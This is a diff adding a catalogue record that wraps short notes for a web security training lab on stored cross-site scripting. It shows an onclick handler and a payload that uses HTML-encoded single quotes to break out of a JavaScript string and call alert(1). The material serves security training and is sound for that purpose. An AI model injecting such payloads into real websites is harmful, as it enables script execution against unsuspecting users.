@@ -1,0 +1,27 @@
+id: wsa/xss/lab-23/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-23/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-23/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 5e68961cf0e1487ed389010b6154d538f9d122127f4448020aae4badbd310232
+ingest_hash: 0dbcb24e58c71c542de70b7faf43600e36ef8e8db96d9f04c7b98f7eec5076ec
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #23 - Stored XSS into onclick event with angle brackets and double quotes HTML-encoded and single quotes and backslash escaped
+
+  Target Goal - Perform an XSS attack that calls the alert function when the comment author name is clicked.
+
+  Analysis:
+
+  onclick="var tracker={track(){}};tracker.track('http://www.test.ca&apos;-alert(1)-&apos;');">
+
+  http://www.test.ca&apos;-alert(1)-&apos;
